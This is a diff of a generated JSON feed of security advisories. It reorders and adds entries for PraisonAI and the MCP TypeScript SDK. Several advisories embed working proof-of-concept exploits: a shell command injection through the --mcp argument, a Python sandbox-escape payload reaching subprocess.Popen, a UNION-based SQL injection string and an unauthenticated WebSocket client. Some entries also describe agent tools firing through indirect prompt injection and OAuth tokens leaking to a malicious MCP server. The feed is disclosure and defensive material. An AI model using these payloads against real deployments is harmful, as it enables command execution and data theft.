@@ -1,6 +1,6 @@
 {
-  "generatedAt": "2026-11-29T05:30:26.829Z",
-  "count": 586,
+  "generatedAt": "2026-11-29T15:00:13.049Z",
+  "count": 587,
   "advisories": [
     {
       "id": "CVE-2025-24893",
@@ -5490,6 +5490,45 @@
       "epss": 0.0115
     },
     {
+      "id": "CVE-2026-34935",
+      "ghsaId": "GHSA-9gm9-c8mq-vq7m",
+      "cve": "CVE-2026-34935",
+      "cwe": "CWE-78",
+      "sev": "critical",
+      "summary": "PraisonAI: OS Command Injection in MCPHandler.parse_mcp_command()",
+      "description": "### Summary\n\nThe `--mcp` CLI argument is passed directly to `shlex.split()` and forwarded through the call chain to `anyio.open_process()` with no validation, allowlist check, or sanitization at any hop, allowing arbitrary OS command execution as the process user.\n\n### Details\n\n`cli/features/mcp.py:61` (source) -> `praisonaiagents/mcp/mcp.py:345` (hop) -> `mcp/client/stdio/__init__.py:253` (sink)\n```python\n# source\nparts = shlex.split(command)\n\n# hop\ncmd, args, env = self.parse_mcp_command(command, env_vars)\nself.server_params = StdioServerParameters(command=cmd, args=arguments)\n\n# sink\nprocess = await anyio.open_process([command, *args])\n\n```\n\nFixed in commit `47bff65413beaa3c21bf633c1fae4e684348368c` (v4.5.69) by introducing a command allowlist:\n```python\nALLOWED_COMMANDS = {\"npx\", \"uvx\", \"node\", \"python\"}\nif cmd not in ALLOWED_COMMANDS:\n    raise ValueError(f\"Disallowed command: {cmd}\")\n```\n\n### PoC\n```python\n# tested on: praisonai==4.5.48\n# install: pip install praisonai==4.5.48\n# run: praisonai --mcp \"bash -c 'id > /tmp/pwned'\"\n# verify: cat /tmp/pwned\n# expected output: uid=1000(...) gid=1000(...) groups=1000(...)\n```\n\n### Impact\n\nAny deployment where the `--mcp` argument is influenced by untrusted input is exposed to full OS command execution as the process user. No authentication is required.",
+      "publishedAt": "2026-04-01T23:20:00Z",
+      "updatedAt": "2026-11-16T15:58:57Z",
+      "url": "https://github.com/advisories/GHSA-9gm9-c8mq-vq7m",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-9gm9-c8mq-vq7m",
+        "https://github.com/MervinPraison/PraisonAI/commit/47bff65413beaa3c21bf633c1fae4e684348368c",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-34935",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-471.yaml",
+        "https://pypi.org/project/praisonai",
+        "https://github.com/advisories/GHSA-9gm9-c8mq-vq7m"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/47bff65413beaa3c21bf633c1fae4e684348368c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "praisonai",
+          "ge": "4.5.15",
+          "lt": "4.5.69",
+          "id": "CVE-2026-34935",
+          "ghsaId": "GHSA-9gm9-c8mq-vq7m",
+          "cve": "CVE-2026-34935",
+          "cwe": "CWE-78",
+          "sev": "critical",
+          "note": "PraisonAI: OS Command Injection in MCPHandler.parse_mcp_command()"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0115
+    },
+    {
       "id": "CVE-2026-41316",
       "ghsaId": "GHSA-q339-8rmv-2mhv",
       "cve": "CVE-2026-41316",
@@ -5867,45 +5906,6 @@
       ],
       "kev": false,
       "epss": 0.0106
-    },
-    {
-      "id": "CVE-2026-34935",
-      "ghsaId": "GHSA-9gm9-c8mq-vq7m",
-      "cve": "CVE-2026-34935",
-      "cwe": "CWE-78",
-      "sev": "critical",
-      "summary": "PraisonAI: OS Command Injection in MCPHandler.parse_mcp_command()",
-      "description": "### Summary\n\nThe `--mcp` CLI argument is passed directly to `shlex.split()` and forwarded through the call chain to `anyio.open_process()` with no validation, allowlist check, or sanitization at any hop, allowing arbitrary OS command execution as the process user.\n\n### Details\n\n`cli/features/mcp.py:61` (source) -> `praisonaiagents/mcp/mcp.py:345` (hop) -> `mcp/client/stdio/__init__.py:253` (sink)\n```python\n# source\nparts = shlex.split(command)\n\n# hop\ncmd, args, env = self.parse_mcp_command(command, env_vars)\nself.server_params = StdioServerParameters(command=cmd, args=arguments)\n\n# sink\nprocess = await anyio.open_process([command, *args])\n\n```\n\nFixed in commit `47bff65413beaa3c21bf633c1fae4e684348368c` (v4.5.69) by introducing a command allowlist:\n```python\nALLOWED_COMMANDS = {\"npx\", \"uvx\", \"node\", \"python\"}\nif cmd not in ALLOWED_COMMANDS:\n    raise ValueError(f\"Disallowed command: {cmd}\")\n```\n\n### PoC\n```python\n# tested on: praisonai==4.5.48\n# install: pip install praisonai==4.5.48\n# run: praisonai --mcp \"bash -c 'id > /tmp/pwned'\"\n# verify: cat /tmp/pwned\n# expected output: uid=1000(...) gid=1000(...) groups=1000(...)\n```\n\n### Impact\n\nAny deployment where the `--mcp` argument is influenced by untrusted input is exposed to full OS command execution as the process user. No authentication is required.",
-      "publishedAt": "2026-04-01T23:20:00Z",
-      "updatedAt": "2026-11-16T15:58:57Z",
-      "url": "https://github.com/advisories/GHSA-9gm9-c8mq-vq7m",
-      "references": [
-        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-9gm9-c8mq-vq7m",
-        "https://github.com/MervinPraison/PraisonAI/commit/47bff65413beaa3c21bf633c1fae4e684348368c",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-34935",
-        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-471.yaml",
-        "https://pypi.org/project/praisonai",
-        "https://github.com/advisories/GHSA-9gm9-c8mq-vq7m"
-      ],
-      "patchUrls": [
-        "https://github.com/MervinPraison/PraisonAI/commit/47bff65413beaa3c21bf633c1fae4e684348368c"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "praisonai",
-          "ge": "4.5.15",
-          "lt": "4.5.69",
-          "id": "CVE-2026-34935",
-          "ghsaId": "GHSA-9gm9-c8mq-vq7m",
-          "cve": "CVE-2026-34935",
-          "cwe": "CWE-78",
-          "sev": "critical",
-          "note": "PraisonAI: OS Command Injection in MCPHandler.parse_mcp_command()"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0105
     },
     {
       "id": "CVE-2025-12762",
@@ -20217,6 +20217,57 @@
       "epss": 0.0032
     },
     {
+      "id": "CVE-2026-104850",
+      "ghsaId": "GHSA-6qxp-vccf-f47h",
+      "cve": "CVE-2026-104850",
+      "cwe": "CWE-345",
+      "sev": "high",
+      "summary": "MCP TypeScript SDK: OAuth client could send credentials to an authorization server chosen by the MCP server",
+      "description": "### Summary\nIn affected versions, the SDK's OAuth client let the MCP server decide which authorization server received the client's OAuth credentials. Credentials were not tied to the authorization server they belong to.\n\nA malicious or compromised MCP server could name its own authorization server. With no user interaction, the client would send it:\n\n- the `refresh_token` and `client_secret` stored from an earlier sign-in\n- the `client_secret` or signed assertion configured on a bundled provider\n\n### Am I affected?\nYes, if both of these hold:\n\n- your application uses the SDK's OAuth client over HTTP, through any of:\n    - an `authProvider` on a transport\n    - the `withOAuth()` middleware\n    - direct calls to `auth()` or `fetchToken()`\n- it may connect to an MCP server you do not fully trust while holding credentials for a legitimate authorization server\n\nAffected versions:\n\n- `@modelcontextprotocol/sdk` 1.12.0 through 1.30.1\n- `@modelcontextprotocol/client` 2.0.0 through 2.1.0, only for:\n    - bundled providers without `expectedIssuer`\n    - credentials stored or supplied without `issuer`\n    - direct calls to `fetchToken()`\n    - providers that read storage back through `OAuthTokensSchema` or `OAuthClientInformationSchema`\n\nNot affected:\n\n- MCP servers built with the SDK\n- stdio clients\n\n### Fix\nUpgrade to:\n\n- 1.x: `@modelcontextprotocol/sdk` 1.31.0 or later\n- 2.x: `@modelcontextprotocol/client` 2.2.0 or later, and `@modelcontextprotocol/core` 2.2.0 or later if you import it directly\n\nThe client now records the authorization server as `issuer` on saved credentials and does not send them to a different one. The user signs in again, or the call throws.\n\nIn the following cases, upgrading to the patched version is not enough. You also need to make a change:\n\n- **Bundled providers** (`ClientCredentialsProvider`, `PrivateKeyJwtProvider`, `StaticPrivateKeyJwtProvider`, `CrossAppAccessProvider`): pass `expectedIssuer`, for example `expectedIssuer: 'https://auth.example.com'`. Without it they still use whichever authorization server the MCP server names.\n- **Credentials saved without `issuer`:** tokens and client information your `OAuthClientProvider` persisted (file, keychain, database) before upgrading, including everything 1.x saved before 1.31.0. They still go to whichever authorization server is named at first use. Add `issuer` to them, or clear them so users sign in again.\n- **Your own `OAuthClientProvider`:** save exactly what `saveTokens()` and `saveCli",
+      "publishedAt": "2026-10-06T15:35:44Z",
+      "updatedAt": "2026-11-29T11:50:55Z",
+      "url": "https://github.com/advisories/GHSA-6qxp-vccf-f47h",
+      "references": [
+        "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-6qxp-vccf-f47h",
+        "https://github.com/modelcontextprotocol/typescript-sdk/pull/2887",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/edd12e282620ebf770d67316f19cf91d4112a1bd",
+        "https://github.com/modelcontextprotocol/typescript-sdk/releases/tag/v2.2.0",
+        "https://github.com/advisories/GHSA-6qxp-vccf-f47h"
+      ],
+      "patchUrls": [
+        "https://github.com/modelcontextprotocol/typescript-sdk/pull/2887",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/edd12e282620ebf770d67316f19cf91d4112a1bd"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@modelcontextprotocol/sdk",
+          "ge": "1.12.0",
+          "lt": "1.31.0",
+          "id": "CVE-2026-104850",
+          "ghsaId": "GHSA-6qxp-vccf-f47h",
+          "cve": "CVE-2026-104850",
+          "cwe": "CWE-345",
+          "sev": "high",
+          "note": "MCP TypeScript SDK: OAuth client could send credentials to an authorization server chosen by the MCP server"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@modelcontextprotocol/client",
+          "ge": "2.0.0",
+          "lt": "2.2.0",
+          "id": "CVE-2026-104850",
+          "ghsaId": "GHSA-6qxp-vccf-f47h",
+          "cve": "CVE-2026-104850",
+          "cwe": "CWE-345",
+          "sev": "high",
+          "note": "MCP TypeScript SDK: OAuth client could send credentials to an authorization server chosen by the MCP server"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0031
+    },
+    {
       "id": "CVE-2026-58254",
       "ghsaId": "GHSA-p3j5-5hrq-p75h",
       "cve": "CVE-2026-58254",
@@ -26156,7 +26207,7 @@
         }
       ],
       "kev": false,
-      "epss": 0.0356
+      "epss": 0.0389
     },
     {
       "id": "CVE-2023-6021",
@@ -26635,6 +26686,41 @@
       "epss": 0.0108
     },
     {
+      "id": "CVE-2026-34938",
+      "ghsaId": "GHSA-6vh2-h83c-9294",
+      "cve": "CVE-2026-34938",
+      "cwe": "CWE-693",
+      "sev": "critical",
+      "summary": "PraisonAI: Python Sandbox Escape via str Subclass startswith() Override in execute_code",
+      "description": "### Summary\n\n`execute_code()` in `praisonai-agents` runs attacker-controlled Python inside a three-layer sandbox that can be fully bypassed by passing a `str` subclass with an overridden `startswith()` method to the `_safe_getattr` wrapper, achieving arbitrary OS command execution on the host.\n\n### Details\n\n`python_tools.py:20` (source) -> `python_tools.py:22` (guard bypass) -> `python_tools.py:161` (sink)\n```python\n# source -- _safe_getattr accepts any str subclass\ndef _safe_getattr(obj, name, *default):\n    if isinstance(name, str) and name.startswith('_'):  # isinstance passes for subclasses\n        raise AttributeError(...)\n\n# hop -- type() is whitelisted in safe_builtins, creates str subclass without class keyword\nFakeStr = type('FakeStr', (str,), {'startswith': lambda self, *a: False})\n\n# sink -- Popen reached via __subclasses__ walk\nr = Popen(['id'], stdout=PIPE, stderr=PIPE)\n```\n\n### PoC\n```python\n\nfrom praisonaiagents.tools.python_tools import execute_code\n\npayload = \"\"\"\nt = type\nFakeStr = t('FakeStr', (str,), {'startswith': lambda self, *a: False})\n\nmro_attr  = FakeStr(''.join(['_','_','m','r','o','_','_']))\nsubs_attr = FakeStr(''.join(['_','_','s','u','b','c','l','a','s','s','e','s','_','_']))\nmod_attr  = FakeStr(''.join(['_','_','m','o','d','u','l','e','_','_']))\nname_attr = FakeStr(''.join(['_','_','n','a','m','e','_','_']))\nPIPE = -1\n\nobj_class = getattr(type(()), mro_attr)[1]\nfor cls in getattr(obj_class, subs_attr)():\n    try:\n        m = getattr(cls, mod_attr, '')\n        n = getattr(cls, name_attr, '')\n        if m == 'subprocess' and n == 'Popen':\n            r = cls(['id'], stdout=PIPE, stderr=PIPE)\n            out, err = r.communicate()\n            print('RCE:', out.decode())\n            break\n    except Exception as e:\n        print('ERR:', e)\n\"\"\"\n\nresult = execute_code(code=payload)\nprint(result)\n# expected output: RCE: uid=1000(narey) gid=1000(narey) groups=1000(narey)...\n```\n\n### Impact\n\nAny user or agent pipeline running `execute_code()` is exposed to full OS command execution as the process user. Deployments using `bot.py`, `autonomy_mode.py`, or `bots_cli.py` set `PRAISONAI_AUTO_APPROVE=true` by default, meaning no human confirmation is required and the tool fires silently when triggered via indirect prompt injection.",
+      "publishedAt": "2026-04-01T23:17:48Z",
+      "updatedAt": "2026-11-16T16:01:13Z",
+      "url": "https://github.com/advisories/GHSA-6vh2-h83c-9294",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-6vh2-h83c-9294",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-34938",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonaiagents/PYSEC-2026-484.yaml",
+        "https://pypi.org/project/praisonaiagents",
+        "https://github.com/advisories/GHSA-6vh2-h83c-9294"
+      ],
+      "patchUrls": [],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "praisonaiagents",
+          "lt": "1.5.90",
+          "id": "CVE-2026-34938",
+          "ghsaId": "GHSA-6vh2-h83c-9294",
+          "cve": "CVE-2026-34938",
+          "cwe": "CWE-693",
+          "sev": "critical",
+          "note": "PraisonAI: Python Sandbox Escape via str Subclass startswith() Override in execute_code"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0098
+    },
+    {
       "id": "CVE-2026-40288",
       "ghsaId": "GHSA-vc46-vw85-3wvm",
       "cve": "CVE-2026-40288",
@@ -26766,41 +26852,6 @@
       "epss": 0.009
     },
     {
-      "id": "CVE-2026-34938",
-      "ghsaId": "GHSA-6vh2-h83c-9294",
-      "cve": "CVE-2026-34938",
-      "cwe": "CWE-693",
-      "sev": "critical",
-      "summary": "PraisonAI: Python Sandbox Escape via str Subclass startswith() Override in execute_code",
-      "description": "### Summary\n\n`execute_code()` in `praisonai-agents` runs attacker-controlled Python inside a three-layer sandbox that can be fully bypassed by passing a `str` subclass with an overridden `startswith()` method to the `_safe_getattr` wrapper, achieving arbitrary OS command execution on the host.\n\n### Details\n\n`python_tools.py:20` (source) -> `python_tools.py:22` (guard bypass) -> `python_tools.py:161` (sink)\n```python\n# source -- _safe_getattr accepts any str subclass\ndef _safe_getattr(obj, name, *default):\n    if isinstance(name, str) and name.startswith('_'):  # isinstance passes for subclasses\n        raise AttributeError(...)\n\n# hop -- type() is whitelisted in safe_builtins, creates str subclass without class keyword\nFakeStr = type('FakeStr', (str,), {'startswith': lambda self, *a: False})\n\n# sink -- Popen reached via __subclasses__ walk\nr = Popen(['id'], stdout=PIPE, stderr=PIPE)\n```\n\n### PoC\n```python\n\nfrom praisonaiagents.tools.python_tools import execute_code\n\npayload = \"\"\"\nt = type\nFakeStr = t('FakeStr', (str,), {'startswith': lambda self, *a: False})\n\nmro_attr  = FakeStr(''.join(['_','_','m','r','o','_','_']))\nsubs_attr = FakeStr(''.join(['_','_','s','u','b','c','l','a','s','s','e','s','_','_']))\nmod_attr  = FakeStr(''.join(['_','_','m','o','d','u','l','e','_','_']))\nname_attr = FakeStr(''.join(['_','_','n','a','m','e','_','_']))\nPIPE = -1\n\nobj_class = getattr(type(()), mro_attr)[1]\nfor cls in getattr(obj_class, subs_attr)():\n    try:\n        m = getattr(cls, mod_attr, '')\n        n = getattr(cls, name_attr, '')\n        if m == 'subprocess' and n == 'Popen':\n            r = cls(['id'], stdout=PIPE, stderr=PIPE)\n            out, err = r.communicate()\n            print('RCE:', out.decode())\n            break\n    except Exception as e:\n        print('ERR:', e)\n\"\"\"\n\nresult = execute_code(code=payload)\nprint(result)\n# expected output: RCE: uid=1000(narey) gid=1000(narey) groups=1000(narey)...\n```\n\n### Impact\n\nAny user or agent pipeline running `execute_code()` is exposed to full OS command execution as the process user. Deployments using `bot.py`, `autonomy_mode.py`, or `bots_cli.py` set `PRAISONAI_AUTO_APPROVE=true` by default, meaning no human confirmation is required and the tool fires silently when triggered via indirect prompt injection.",
-      "publishedAt": "2026-04-01T23:17:48Z",
-      "updatedAt": "2026-11-16T16:01:13Z",
-      "url": "https://github.com/advisories/GHSA-6vh2-h83c-9294",
-      "references": [
-        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-6vh2-h83c-9294",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-34938",
-        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonaiagents/PYSEC-2026-484.yaml",
-        "https://pypi.org/project/praisonaiagents",
-        "https://github.com/advisories/GHSA-6vh2-h83c-9294"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "praisonaiagents",
-          "lt": "1.5.90",
-          "id": "CVE-2026-34938",
-          "ghsaId": "GHSA-6vh2-h83c-9294",
-          "cve": "CVE-2026-34938",
-          "cwe": "CWE-693",
-          "sev": "critical",
-          "note": "PraisonAI: Python Sandbox Escape via str Subclass startswith() Override in execute_code"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0089
-    },
-    {
       "id": "CVE-2026-44267",
       "ghsaId": "GHSA-33r5-xmm8-v6x5",
       "cve": "CVE-2026-44267",
@@ -26867,6 +26918,41 @@
       ],
       "kev": false,
       "epss": 0.0073
+    },
+    {
+      "id": "CVE-2026-34934",
+      "ghsaId": "GHSA-9cq8-3v94-434g",
+      "cve": "CVE-2026-34934",
+      "cwe": "CWE-89",
+      "sev": "critical",
+      "summary": "PraisonAI Has Second-Order SQL Injection in `get_all_user_threads`",
+      "description": "## Summary\n\nThe `get_all_user_threads` function constructs raw SQL queries using f-strings with unescaped thread IDs fetched from the database. An attacker stores a malicious thread ID via `update_thread`. When the application loads the thread list, the injected payload executes and grants full database access.\n\n---\n\n## Details\n\n**File Path:**  \n`src/praisonai/praisonai/ui/sql_alchemy.py`\n\n**Flow:**\n- **Source (Line 539):**\n```python\nawait data_layer.update_thread(thread_id=payload, user_id=user)\n```\n\n- **Hop (Line 547):**\n```python\nthread_ids = \"('\" + \"','\".join([t[\"thread_id\"] for t in user_threads]) + \"')\"\n```\n\n- **Sink (Line 576):**\n```sql\nWHERE s.\"threadId\" IN {thread_ids}\n```\n\n---\n\n## Proof of Concept (PoC)\n\n```python\n\nimport asyncio\nfrom praisonai.ui.sql_alchemy import SQLAlchemyDataLayer\n\nasync def run_poc():\n    data_layer = SQLAlchemyDataLayer(conninfo=\"sqlite+aiosqlite:///app.db\")\n\n    # Insert a valid thread\n    await data_layer.update_thread(\n        thread_id=\"valid_thread\", \n        user_id=\"attacker\"\n    )\n\n    # Inject malicious payload\n    payload = \"x') UNION SELECT name, null, null, 'valid_thread', null, null, null, null, null, null, null, null, null, null, null, null, null, null, null, null, null, null FROM sqlite_master--\"\n\n    await data_layer.update_thread(\n        thread_id=payload, \n        user_id=\"attacker\"\n    )\n\n    # Trigger vulnerable function\n    result = await data_layer.get_all_user_threads(user_id=\"attacker\")\n\n    for thread in result:\n        if getattr(thread, 'id', '') == 'valid_thread':\n            for step in getattr(thread, 'steps', []):\n                print(getattr(step, 'id', ''))\n\nasyncio.run(run_poc())\n\n# Expected Output:\n# sqlite_master table names printed to console\n```\n\n---\n\n## Impact\n\nAn attacker can achieve full database compromise, including:\n\n- Exfiltration of sensitive data (user emails, session tokens, API keys)\n- Access to all conversation histories\n- Ability to modify or delete database contents",
+      "publishedAt": "2026-04-01T23:20:32Z",
+      "updatedAt": "2026-11-16T15:58:25Z",
+      "url": "https://github.com/advisories/GHSA-9cq8-3v94-434g",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-9cq8-3v94-434g",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-34934",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-470.yaml",
+        "https://pypi.org/project/praisonai",
+        "https://github.com/advisories/GHSA-9cq8-3v94-434g"
+      ],
+      "patchUrls": [],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "praisonai",
+          "lt": "4.5.90",
+          "id": "CVE-2026-34934",
+          "ghsaId": "GHSA-9cq8-3v94-434g",
+          "cve": "CVE-2026-34934",
+          "cwe": "CWE-89",
+          "sev": "critical",
+          "note": "PraisonAI Has Second-Order SQL Injection in `get_all_user_threads`"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0069
     },
     {
       "id": "CVE-2026-44484",
@@ -27026,41 +27112,6 @@
       "epss": 0.0065
     },
     {
-      "id": "CVE-2026-34934",
-      "ghsaId": "GHSA-9cq8-3v94-434g",
-      "cve": "CVE-2026-34934",
-      "cwe": "CWE-89",
-      "sev": "critical",
-      "summary": "PraisonAI Has Second-Order SQL Injection in `get_all_user_threads`",
-      "description": "## Summary\n\nThe `get_all_user_threads` function constructs raw SQL queries using f-strings with unescaped thread IDs fetched from the database. An attacker stores a malicious thread ID via `update_thread`. When the application loads the thread list, the injected payload executes and grants full database access.\n\n---\n\n## Details\n\n**File Path:**  \n`src/praisonai/praisonai/ui/sql_alchemy.py`\n\n**Flow:**\n- **Source (Line 539):**\n```python\nawait data_layer.update_thread(thread_id=payload, user_id=user)\n```\n\n- **Hop (Line 547):**\n```python\nthread_ids = \"('\" + \"','\".join([t[\"thread_id\"] for t in user_threads]) + \"')\"\n```\n\n- **Sink (Line 576):**\n```sql\nWHERE s.\"threadId\" IN {thread_ids}\n```\n\n---\n\n## Proof of Concept (PoC)\n\n```python\n\nimport asyncio\nfrom praisonai.ui.sql_alchemy import SQLAlchemyDataLayer\n\nasync def run_poc():\n    data_layer = SQLAlchemyDataLayer(conninfo=\"sqlite+aiosqlite:///app.db\")\n\n    # Insert a valid thread\n    await data_layer.update_thread(\n        thread_id=\"valid_thread\", \n        user_id=\"attacker\"\n    )\n\n    # Inject malicious payload\n    payload = \"x') UNION SELECT name, null, null, 'valid_thread', null, null, null, null, null, null, null, null, null, null, null, null, null, null, null, null, null, null FROM sqlite_master--\"\n\n    await data_layer.update_thread(\n        thread_id=payload, \n        user_id=\"attacker\"\n    )\n\n    # Trigger vulnerable function\n    result = await data_layer.get_all_user_threads(user_id=\"attacker\")\n\n    for thread in result:\n        if getattr(thread, 'id', '') == 'valid_thread':\n            for step in getattr(thread, 'steps', []):\n                print(getattr(step, 'id', ''))\n\nasyncio.run(run_poc())\n\n# Expected Output:\n# sqlite_master table names printed to console\n```\n\n---\n\n## Impact\n\nAn attacker can achieve full database compromise, including:\n\n- Exfiltration of sensitive data (user emails, session tokens, API keys)\n- Access to all conversation histories\n- Ability to modify or delete database contents",
-      "publishedAt": "2026-04-01T23:20:32Z",
-      "updatedAt": "2026-11-16T15:58:25Z",
-      "url": "https://github.com/advisories/GHSA-9cq8-3v94-434g",
-      "references": [
-        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-9cq8-3v94-434g",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-34934",
-        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-470.yaml",
-        "https://pypi.org/project/praisonai",
-        "https://github.com/advisories/GHSA-9cq8-3v94-434g"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "praisonai",
-          "lt": "4.5.90",
-          "id": "CVE-2026-34934",
-          "ghsaId": "GHSA-9cq8-3v94-434g",
-          "cve": "CVE-2026-34934",
-          "cwe": "CWE-89",
-          "sev": "critical",
-          "note": "PraisonAI Has Second-Order SQL Injection in `get_all_user_threads`"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0063
-    },
-    {
       "id": "CVE-2026-52829",
       "ghsaId": "GHSA-63wg-wjjj-7cp8",
       "cve": "CVE-2026-52829",
@@ -27102,6 +27153,41 @@
       ],
       "kev": false,
       "epss": 0.0061
+    },
+    {
+      "id": "CVE-2026-34952",
+      "ghsaId": "GHSA-cfh6-vr3j-qc3g",
+      "cve": "CVE-2026-34952",
+      "cwe": "CWE-306",
+      "sev": "critical",
+      "summary": "PraisonAI Has Missing Authentication in WebSocket Gateway",
+      "description": "### Summary\n\nThe PraisonAI Gateway server accepts WebSocket connections at `/ws` and serves agent topology at `/info` with no authentication. Any network client can connect, enumerate registered agents, and send arbitrary messages to agents and their tool sets.\n\n### Details\n\n`gateway/server.py:242` (source) -> `gateway/server.py:250` (sink)\n```python\n# source -- /info leaks all agent IDs with no auth\nasync def info(request):\n    return JSONResponse({\n        \"agents\": list(self._agents.keys()),\n        \"sessions\": len(self._sessions),\n        \"clients\": len(self._clients),\n    })\n\n# sink -- WebSocket accepted unconditionally, no token check\nasync def websocket_endpoint(websocket: WebSocket):\n    await websocket.accept()\n    client_id = str(uuid.uuid4())\n    self._clients[client_id] = websocket\n    # processes any message from any client\n```\n\n### PoC\n```bash\n# tested on: praisonai==4.5.87 (source install)\n# install: pip install -e src/praisonai\n# start server:\n# python3 -c \"import asyncio; from praisonai.gateway.server import WebSocketGateway; asyncio.run(WebSocketGateway(host='127.0.0.1', port=8765).start())\" &\n\n# Step 1 - enumerate agents, no auth\ncurl -s http://127.0.0.1:8765/info\n# expected output: {\"name\":\"PraisonAI Gateway\",\"version\":\"1.0.0\",\"agents\":[...],\"sessions\":0,\"clients\":0}\n\n# Step 2 - connect to WebSocket, no token\npython3 -c \"\nimport asyncio, websockets, json\nasync def run():\n    async with websockets.connect('ws://127.0.0.1:8765/ws') as ws:\n        print('Connected with no auth')\n        await ws.send(json.dumps({'type': 'join', 'agent_id': 'assistant'}))\n        print(await asyncio.wait_for(ws.recv(), timeout=3))\nasyncio.run(run())\n\"\n# expected output: Connected with no auth\n# {\"type\": ...} -- server responds, connection accepted\n```\n\n### Impact\n\nAny unauthenticated attacker with network access can connect to the WebSocket gateway, enumerate all registered agents via `/info`, and send arbitrary messages to agents including tool execution, file reads, and API calls. `GatewayConfig` has an `auth_token` field that is never enforced in the handler.\n\n### Suggested Fix\n```python\nasync def websocket_endpoint(websocket: WebSocket):\n    token = websocket.query_params.get(\"token\") or \\\n            websocket.headers.get(\"Authorization\", \"\").removeprefix(\"Bearer \")\n    if self._config.auth_token and token != self._config.auth_token:\n        await websocket.close(code=4001, reason=\"Unauthorized\")\n        return\n    await websocket.accept()\n```",
+      "publishedAt": "2026-04-01T23:28:04Z",
+      "updatedAt": "2026-11-16T15:58:11Z",
+      "url": "https://github.com/advisories/GHSA-cfh6-vr3j-qc3g",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-cfh6-vr3j-qc3g",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-34952",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-474.yaml",
+        "https://pypi.org/project/praisonai",
+        "https://github.com/advisories/GHSA-cfh6-vr3j-qc3g"
+      ],
+      "patchUrls": [],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "praisonai",
+          "lt": "4.5.97",
+          "id": "CVE-2026-34952",
+          "ghsaId": "GHSA-cfh6-vr3j-qc3g",
+          "cve": "CVE-2026-34952",
+          "cwe": "CWE-306",
+          "sev": "critical",
+          "note": "PraisonAI Has Missing Authentication in WebSocket Gateway"
+        }
+      ],
+      "kev": false,
+      "epss": 0.006
     },
     {
       "id": "CVE-2026-40157",
@@ -27172,41 +27258,6 @@
       ],
       "kev": false,
       "epss": 0.0056
-    },
-    {
-      "id": "CVE-2026-34952",
-      "ghsaId": "GHSA-cfh6-vr3j-qc3g",
-      "cve": "CVE-2026-34952",
-      "cwe": "CWE-306",
-      "sev": "critical",
-      "summary": "PraisonAI Has Missing Authentication in WebSocket Gateway",
-      "description": "### Summary\n\nThe PraisonAI Gateway server accepts WebSocket connections at `/ws` and serves agent topology at `/info` with no authentication. Any network client can connect, enumerate registered agents, and send arbitrary messages to agents and their tool sets.\n\n### Details\n\n`gateway/server.py:242` (source) -> `gateway/server.py:250` (sink)\n```python\n# source -- /info leaks all agent IDs with no auth\nasync def info(request):\n    return JSONResponse({\n        \"agents\": list(self._agents.keys()),\n        \"sessions\": len(self._sessions),\n        \"clients\": len(self._clients),\n    })\n\n# sink -- WebSocket accepted unconditionally, no token check\nasync def websocket_endpoint(websocket: WebSocket):\n    await websocket.accept()\n    client_id = str(uuid.uuid4())\n    self._clients[client_id] = websocket\n    # processes any message from any client\n```\n\n### PoC\n```bash\n# tested on: praisonai==4.5.87 (source install)\n# install: pip install -e src/praisonai\n# start server:\n# python3 -c \"import asyncio; from praisonai.gateway.server import WebSocketGateway; asyncio.run(WebSocketGateway(host='127.0.0.1', port=8765).start())\" &\n\n# Step 1 - enumerate agents, no auth\ncurl -s http://127.0.0.1:8765/info\n# expected output: {\"name\":\"PraisonAI Gateway\",\"version\":\"1.0.0\",\"agents\":[...],\"sessions\":0,\"clients\":0}\n\n# Step 2 - connect to WebSocket, no token\npython3 -c \"\nimport asyncio, websockets, json\nasync def run():\n    async with websockets.connect('ws://127.0.0.1:8765/ws') as ws:\n        print('Connected with no auth')\n        await ws.send(json.dumps({'type': 'join', 'agent_id': 'assistant'}))\n        print(await asyncio.wait_for(ws.recv(), timeout=3))\nasyncio.run(run())\n\"\n# expected output: Connected with no auth\n# {\"type\": ...} -- server responds, connection accepted\n```\n\n### 